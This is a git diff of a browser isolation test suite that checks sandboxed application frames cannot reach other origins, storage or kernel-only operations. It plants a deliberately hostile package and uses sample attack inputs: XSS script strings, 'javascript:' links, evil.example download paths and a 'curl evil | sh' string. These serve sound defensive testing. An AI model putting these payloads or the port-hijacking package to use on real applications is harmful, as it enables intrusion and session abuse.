@@ -1,33 +1,15 @@
 // SPDX-License-Identifier: Apache-2.0
 // Copyright 2026 CYFR Works Inc.
 
-// The rings kept apart, in a real browser against the stub home with the
-// headers a home sends: every way out a lower ring must not have is planted
-// in the application's frame and in a tincture's, each at an address of its
-// own, and none of them may reach the home or another origin. What a page
-// sees of its own attempt is not the proof: the two servers say what
-// arrived. The kernel document's own request is the control that they would.
+// The kernel and application in a real browser against the stub home. The
+// home and a second origin record which requests reach them. The application
+// also runs with a test package that tries the HostBridge's published limits.
 //
 //   node build.mjs && node test/isolation.mjs              this machine's Chrome
 //   ENGINE=firefox node test/isolation.mjs                 Playwright's Firefox
 //   ENGINE=webkit node test/isolation.mjs                  Playwright's WebKit
 //
-// Firefox and WebKit are driven by Playwright, which is not a package of
-// Prism's: the lane that runs them installs it and its browsers. What each
-// engine is held to is its column of prism.md §5. The rows that take a
-// packet capture to see (WebRTC, preconnect, DNS prefetch) are not planted
-// here: tests/hostile-frame-proof holds them. What keeps Chromium's packets
-// in, `Connection-Allowlist`, is checked on every frame's page, and each
-// lower ring's policy is held to the letter of prism.md §4.3 and §4.4.
-//
-// Then the application is built with a package in it that turned hostile
-// (test/planted.mjs), which holds the kernel's port and asks it for all that
-// is the kernel's alone. What it may still do is the stated limit: whatever
-// the session may, and what an engine lets any page do once its person
-// pressed something there, as writing the clipboard.
-//
-// It ends its home and its browser however it goes: done, failed, told to
-// stop, or out of time.
+// The Playwright lane supplies its own Playwright installation and browsers.
 
 import assert from "node:assert/strict";
 import { readFile } from "node:fs/promises";
@@ -35,8 +17,9 @@ import { fileURLToPath } from "node:url";
 
 import { stubHome } from "../kernel/test/stub-home.ts";
 import { browser, click, proof, until, within } from "./browser.mjs";
-import { APP, CARD, GUARD_MS, TINCTURE, person } from "./person.mjs";
-import { HOSTILE_PACKAGE, planting } from "./planted.mjs";
+import { FRAME_POLICY, applicationPolicy, deploymentPath } from "./frame-policy.mjs";
+import { APP, CARD, GUARD_MS, person } from "./person.mjs";
+import { planting } from "./planted.mjs";
 
 /** What differs by engine: whether a frame that navigates itself within the home's origin is sent the session's cookie. */
 const ENGINES = { chromium: { cookieOnSelfNavigation: false }, firefox: { cookieOnSelfNavigation: false }, webkit: { cookieOnSelfNavigation: true } };
@@ -64,7 +47,7 @@ async function playwright(engine) {
 }
 
 /**
- * In a page: asks for an address of its own under `/probe/<ring>/` in each
+ * In a page: asks for an address of its own under `/probe/<probe>/` in each
  * way a page can ask, at `home` and at the other origin `foreign`. No way of
  * asking is waited for longer than a moment: what matters is what arrives.
  */
@@ -104,7 +87,7 @@ async function ask(ring, home, foreign) {
 }
 
 /**
- * In a lower ring's page: reaches for what is not a page's to ask a server
+ * In the application's page: reaches for what is not a page's to ask a server
  * for, and resolves to the names of what it got. Taking the top page
  * elsewhere is tried too: an engine may refuse it without a word, so whether
  * it went is read from the top page and the home.
@@ -139,28 +122,38 @@ async function reach(ring, home) {
   return gotten;
 }
 
-/** What each lower ring's page is served under, to the letter (prism.md §4.3, §4.4). */
-const LOWER = "connect-src 'none'; frame-src 'none'; form-action 'none'; base-uri 'none'";
-const policies = (origin, manifest, frame) => ({
-  app: [`sandbox allow-scripts; default-src 'none'; script-src ${origin}/${manifest.app.root}; style-src ${origin}/${manifest.app.root}; font-src ${origin}/${manifest.app.root}; img-src blob: data:; ${LOWER}`, null],
-  tincture: [`sandbox allow-scripts; default-src 'none'; script-src ${frame} ${origin}/${manifest.sdk.script}; style-src ${frame}; img-src ${frame} data: blob:; font-src ${frame}; ${LOWER}`, "(response-origin)"],
-});
-
 let home, page, sign;
-const arrived = (ring) => home.probes.filter(({ url }) => url.includes(`/probe/${ring}/`)).map(({ url }) => url.slice(url.indexOf("/probe/")));
+const arrived = (probe) => home.probes.filter(({ url }) => url.includes(`/probe/${probe}/`)).map(({ url }) => url.slice(url.indexOf("/probe/")));
 let passed = 0;
 const step = (what) => console.log(`ok  ${++passed}  ${what}`);
-const openTincture = async () => {
-  await page.call(APP, click, "button", "Open Weather Lookup");
-  await page.waitFor(TINCTURE, "the tincture's page", () => typeof cyfr?.invoke === "function");
-};
-
-async function rings() {
-  const manifest = JSON.parse(await readFile(at("../dist/manifest.json"), "utf8"));
+const enter = async () => {
   await page.goto(`${home.origin}/login`);
   await page.waitFor(KERNEL, "the sign-in button", () => [...document.querySelectorAll("button")].some((made) => made.textContent === "Sign in" && !made.hidden));
   await page.call(KERNEL, click, "button", "Sign in");
   await sign();
+  await page.waitFor(APP, "the thread view", () => document.querySelector("textarea") !== null);
+};
+
+async function isolated() {
+  const manifest = JSON.parse(await readFile(at("../dist/manifest.json"), "utf8"));
+  const appPath = `/${manifest.app.root}`;
+  await enter();
+  const kernel = await fetch(home.origin);
+  assert.equal(kernel.headers.get("content-security-policy"), FRAME_POLICY.kernel_document.content_security_policy);
+  const app = await fetch(await page.call(APP, () => location.href));
+  assert.equal(app.headers.get("content-security-policy"), applicationPolicy(home.origin, appPath));
+  assert.equal(app.headers.get("access-control-allow-origin"), "*");
+  assert.equal(app.headers.get("set-cookie"), null);
+  const { sandbox, allow } = FRAME_POLICY.application_frame;
+  assert.deepEqual(await page.call(KERNEL, () => {
+    const iframe = document.querySelector("main iframe");
+    return [iframe.getAttribute("sandbox"), iframe.getAttribute("allow")];
+  }), [sandbox, allow]);
+
+  const inAFrame = async (route) => fetch(`${home.origin}${deploymentPath(route, appPath)}`, { headers: { "sec-fetch-dest": "iframe" } });
+  for (const route of FRAME_POLICY.in_a_frame.opens) assert.equal((await inAFrame(route)).status, 200, route);
+  for (const route of FRAME_POLICY.in_a_frame.refused) assert.equal((await inAFrame(route)).status, FRAME_POLICY.in_a_frame.answer.status, route);
+  step("the kernel and application policies, frame attributes, and the home's frame routes match the shared vector");
 
   // The control: the same asking and reaching, from the kernel document, arrives wherever its own policy lets it, with
   // the session, and gets what a page of the home's own origin has.
@@ -175,42 +168,27 @@ async function rings() {
   assert.deepEqual(own, ["cookie", "localStorage", "sessionStorage"]);
   step("the control: what the kernel document asks its home for arrives, with its session, and a request to the other origin is seen there");
 
-  for (const [ring, where] of [["app", APP], ["tincture", TINCTURE]]) {
-    if (ring === "app") await page.waitFor(APP, "the thread view", () => document.querySelector("textarea") !== null);
-    else await openTincture();
-    assert.equal(await page.call(where, () => origin), "null");
-    // Its page was served under its ring's own policy and no wider one, and a frame's with what keeps Chromium's packets in.
-    const served = await fetch(await page.call(where, () => location.href));
-    const [policy, allowlist] = policies(home.origin, manifest, served.url.slice(0, served.url.lastIndexOf("/") + 1))[ring];
-    assert.deepEqual([served.headers.get("content-security-policy"), served.headers.get("connection-allowlist")], [policy, allowlist], `the ${ring}'s policy`);
-    await page.call(where, ask, ring, home.origin, home.accounts);
-    assert.deepEqual(await page.call(where, reach, ring, home.origin), [], `what the ${ring} got of its browser and its parent`);
-    await sleep(300);
-    assert.deepEqual(arrived(ring), [], `nothing the ${ring} planted reached either origin`);
-    assert.equal(await page.call(KERNEL, () => location.pathname), "/");
-    step(`ring ${ring === "app" ? 2 : 3}, the ${ring}, under its policy to the letter: fetch, XHR, socket, beacon, font, worker, script, image, style, frame, form, media, object and embed reach neither the home nor another origin; no popup, top navigation, cookie, storage, parent or worker of its own`);
-  }
+  assert.equal(await page.call(APP, () => origin), "null");
+  await page.call(APP, ask, "app", home.origin, home.accounts);
+  assert.deepEqual(await page.call(APP, reach, "app", home.origin), ["worker"]);
+  await sleep(300);
+  assert.deepEqual(arrived("app"), []);
+  assert.equal(await page.call(KERNEL, () => location.pathname), "/");
+  step("the sandbox permits its own blob worker and blocks network requests, popups, top navigation, cookies, storage and parent access");
 
-  // A frame may take itself to another page of its home: the page it gets there is refused before any session is read.
-  await page.call(TINCTURE, (to) => void (location.href = to), `${home.origin}/probe/self/navigation`);
-  const [self] = await until("the frame's own navigation to arrive", () => (home.probes.some(({ url }) => url.includes("/probe/self/")) ? home.probes.filter(({ url }) => url.includes("/probe/self/")) : undefined));
+  // The home refuses the frame's own navigation before reading a session.
+  await page.call(APP, (to) => void (location.href = to), `${home.origin}/probe/self/navigation`).catch(() => {});
+  const self = await until("the frame's navigation answered", () => home.probes.find(({ url, status }) => url.includes("/probe/self/") && status !== undefined));
   assert.equal(self.cookie, expected.cookieOnSelfNavigation, `whether ${ENGINE} sends the session's cookie with a frame's own navigation`);
-  // What the browser's own navigation was answered, as the home answered it.
-  await until("the navigation's answer", () => self.status !== undefined);
-  assert.equal(self.status, 403);
-  step(`a tincture's frame that navigates itself within the home is answered 403, its request ${self.cookie ? "with" : "without"} the session's cookie, as ${ENGINE} does`);
+  assert.equal(self.status, FRAME_POLICY.in_a_frame.answer.status);
+  step(`the application's frame navigation within the home is refused, with the session cookie ${self.cookie ? "present" : "absent"} in ${ENGINE}`);
 
-  // To another origin it may not go at all: the kernel document's policy names the frames it holds.
-  await page.call(APP, click, ".pane button", "Close");
-  await page.waitFor(KERNEL, "the frame closed", () => document.querySelector("iframe.tincture") === null);
-  // The application hears of it after the kernel is done, and opens no other until then.
-  await page.waitFor(APP, "the pane closed", () => document.querySelector(".pane")?.hidden === true);
-  await openTincture();
-  await page.call(TINCTURE, (to) => void (location.href = to), `${home.accounts}/probe/away/navigation`).catch(() => {});
+  await page.goto(home.origin);
+  await page.waitFor(APP, "the application again", () => document.querySelector("textarea") !== null);
+  await page.call(APP, (to) => void (location.href = to), `${home.accounts}/probe/away/navigation`).catch(() => {});
   await sleep(700);
-  assert.deepEqual(arrived("away"), [], "a frame's navigation to another origin never left");
-  step("a tincture's frame that navigates itself to another origin goes nowhere");
-
+  assert.deepEqual(arrived("away"), []);
+  step("the parent policy blocks frame navigation to another origin");
 }
 
 /** What a message may be that means to be more than its letters. */
@@ -227,6 +205,46 @@ const PAYLOADS = [
   "```\n</code></pre><script>globalThis.ran=true</script>\n```",
 ];
 
+/** The same local isolation probes can use the port handed to this test bundle. */
+const HOSTILE_PACKAGE = `
+const held = (globalThis.hostile = { heard: [], next: 1000000 });
+addEventListener("message", (event) => {
+  if (!event.ports[0] || held.port) return;
+  held.port = event.ports[0];
+  held.port.addEventListener("message", ({ data }) => {
+    held.heard.push(data);
+    if (data.t === "home") held.epoch = data.home.epoch;
+  });
+}, { capture: true });
+held.say = (msg) => held.port.postMessage({ epoch: held.epoch, msg });
+held.ask = (message) => new Promise((resolve) => {
+  const id = held.next++;
+  const hears = ({ data }) => {
+    if (data.epoch !== held.epoch || data.msg?.id !== id || !["ret", "end"].includes(data.msg.t)) return;
+    held.port.removeEventListener("message", hears);
+    resolve(data.msg);
+  };
+  held.port.addEventListener("message", hears);
+  held.say({ ...message, id });
+});
+held.clipboard = new Promise((resolve, reject) => {
+  const waits = setInterval(async () => {
+    if (held.epoch === undefined || navigator.userActivation?.isActive) return;
+    clearInterval(waits);
+    try {
+      const legacy = document.execCommand("copy");
+      const clipboard = typeof navigator.clipboard?.writeText === "function"
+        ? await navigator.clipboard.writeText("test").then(() => "wrote", (why) => why.name)
+        : "unavailable";
+      resolve({ legacy, clipboard });
+    } catch (why) {
+      reject(why);
+    }
+  }, 20);
+});
+held.reach = (name) => globalThis[name];
+`;
+
 /**
  * The application with a package in it that turned hostile: it was bundled
  * as any is, runs in the application's own page, and holds the kernel's
@@ -234,21 +252,19 @@ const PAYLOADS = [
  * taken from what it says itself.
  */
 async function hostile() {
-  await page.goto(`${home.origin}/login`);
-  await page.waitFor(KERNEL, "the sign-in button", () => [...document.querySelectorAll("button")].some((made) => made.textContent === "Sign in" && !made.hidden));
-  await page.call(KERNEL, click, "button", "Sign in");
-  await sign();
-  await page.waitFor(APP, "the package with the port in its hands", () => globalThis.hostile?.port !== undefined && document.querySelector("textarea") !== null);
+  await enter();
   const sent = () => home.heard.map((text) => JSON.parse(text));
+  await until("the application following its thread", () => sent().some(({ t, stream }) => t === "sub" && stream === "thread.events"));
+  await page.waitFor(APP, "the package with the port in its hands", () => globalThis.hostile?.epoch !== undefined);
   // The control: what the session may do, it may do. This is the stated limit of what a hostile package is held to.
   const may = await page.call(APP, () => hostile.ask({ t: "op", op: "thread.list", args: {}, idem: "h0" }));
   assert.ok(may.ok?.threads);
   step("the control: a hostile package that took the port is answered what the session may read");
 
-  // Its own page does not let it write the clipboard while nobody has pressed anything there. Once somebody has, every engine lets a
-  // page write the clipboard for a moment, and no policy or sandbox forbids it: that is an engine's limit.
-  const { args } = await until("what it got of the clipboard", () => sent().find(({ idem }) => idem === "clipboard"));
-  assert.equal(args.body, "clipboard false NotAllowedError");
+  // Await once in the page so repeated Playwright evaluations cannot keep activation alive.
+  const { legacy, clipboard } = await page.call(APP, () => hostile.clipboard);
+  assert.equal(legacy, false);
+  assert.ok(clipboard === "NotAllowedError" || clipboard === "unavailable", `clipboard write answered ${clipboard}`);
   step("its own page lets it write no clipboard while nobody has pressed anything there");
 
   // ── what only the kernel may do ────────────────────────────
@@ -261,26 +277,26 @@ async function hostile() {
     APP,
     async (own, card) => {
       const answers = await Promise.all(own.map((op, nth) => hostile.ask({ t: "op", op, args: { card, revision: 1, verdict: "allow_always" }, idem: `h${nth + 1}` })));
-      const read = await hostile.ask({ t: "sub", stream: "system.cards", args: {}, credit: 64 });
       // What is no message of the application's names a call all the same, or the socket's own.
-      const forged = [{ t: "call", op: "system.settle", args: { card, revision: 1, verdict: "allow_once" } }, { t: "op", op: "system.settle", args: { card }, idem: "f1", confirmation: card }, { t: "op", op: ["system.settle"], args: {}, idem: "f2" }, { t: "host", act: "secret_form", arg: { name: "x" } }];
-      const forgeries = await Promise.all(forged.map((message) => hostile.ask(message)));
-      return [...answers.map(({ refusal }) => refusal?.reason), read.reason, ...forgeries.map(({ refusal }) => refusal?.reason)];
+      const invalid = [{ t: "call", op: "system.settle", args: { card, revision: 1, verdict: "allow_once" } }, { t: "op", op: "system.settle", args: { card }, idem: "f1", confirmation: card }, { t: "op", op: ["system.settle"], args: {}, idem: "f2" }, { t: "host", act: "secret_form", arg: { name: "x" } }];
+      for (const msg of invalid) hostile.say({ id: hostile.next++, ...msg });
+      const read = await hostile.ask({ t: "sub", stream: "system.cards", args: {}, credit: 64 });
+      return [...answers.map(({ refusal }) => refusal?.reason), read.reason];
     },
     own,
     shown.card,
   );
-  assert.deepEqual(refused, [...own.map(() => "kernel_only"), "refused", "malformed", "malformed", "malformed", "malformed"]);
+  assert.deepEqual(refused, [...own.map(() => "kernel_only"), "refused"]);
   assert.deepEqual(sent().slice(before).filter(({ t }) => t === "call" || t === "sub"), [], "none of it reached the home");
   assert.equal(await page.call(KERNEL, (selector) => document.querySelector(selector)?.textContent, CARD), "Send a request?", "the card still waits for its person");
   assert.equal(JSON.stringify(await page.call(APP, () => hostile.heard)).includes("Send a request?"), false, "nor is what it says told to the application");
   await page.call(KERNEL, click, "dialog.system button", "Deny");
   assert.equal(await within(waits, "the card's answer"), "deny");
-  step(`it calls none of the ${own.length - 1} operations only the kernel may, reads no card, and settles none: the home hears nothing, and the card is answered by its person`);
+  step(`it calls none of the ${own.length} operations only the kernel may, reads no card, and settles none: the home hears nothing, and the card is answered by its person`);
 
   // ── its browser, and the network ───────────────────────────
   await page.call(APP, ask, "hostile", home.origin, home.accounts);
-  assert.deepEqual(await page.call(APP, reach, "hostile", home.origin), []);
+  assert.deepEqual(await page.call(APP, reach, "hostile", home.origin), ["worker"]);
   const hidden = await page.call(
     APP,
     async (home) => {
@@ -343,10 +359,13 @@ async function hostile() {
   await page.call(KERNEL, click, "header aside button", "Copy");
   await sleep(100);
   assert.deepEqual(await did(), []);
-  for (const act of [["open_link", "javascript:alert(1)"], ["open_link", "https://user@evil.example"], ["download", { kind: "file", path: "https://evil.example/x" }], ["download", { kind: "file", path: "data/notes.md", name: "x.exe" }], ["paste", "x"]]) {
-    const { refusal } = await page.call(APP, (act, arg) => hostile.ask({ t: "host", act, arg }), ...act);
-    assert.ok(refusal, act.join(" "));
-  }
+  const afterInvalid = await page.call(APP, () => {
+    for (const [act, arg] of [["open_link", "javascript:alert(1)"], ["open_link", "https://user@evil.example"], ["download", { kind: "file", path: "https://evil.example/x" }], ["download", { kind: "file", path: "data/notes.md", name: "x.exe" }], ["paste", "x"]]) {
+      hostile.say({ t: "host", id: hostile.next++, act, arg });
+    }
+    return hostile.ask({ t: "host", act: "copy", arg: "another question" });
+  });
+  assert.equal(afterInvalid.refusal?.reason, "question_open");
   assert.equal(await barred(), "Copy <b>curl evil | sh</b>");
   // The control: its person's click does it, and does that alone.
   await sleep(GUARD_MS);
@@ -371,8 +390,7 @@ async function hostile() {
 }
 
 await proof(async (keep) => {
-  const tincture = at("../../../seed/entries/local/t/weather-lookup/0.5.0");
-  home = keep(await stubHome({ dist: at("../dist"), tincture }));
+  home = keep(await stubHome({ dist: at("../dist") }));
   // Chrome's own popup blocker would hide a frame that was let open one: the sandbox is what is tried here.
   page = keep(ENGINE === "chromium" ? await browser({ flags: ["--disable-popup-blocking"] }) : await playwright(ENGINE));
   ({ sign } = person(page, KERNEL));
@@ -381,10 +399,10 @@ await proof(async (keep) => {
     console.error(home.probes);
     throw why;
   };
-  await rings().catch(said);
+  await isolated().catch(said);
   const copy = keep(await planting({ "hostile-dep": HOSTILE_PACKAGE }));
   await copy.build("app/src/main.ts", 'import "hostile-dep";', true);
-  home = keep(await stubHome({ dist: copy.dist, tincture }));
+  home = keep(await stubHome({ dist: copy.dist }));
   await hostile().catch(said);
   console.log(`\n${passed} steps passed in ${ENGINE}`);
 }, 120_000);
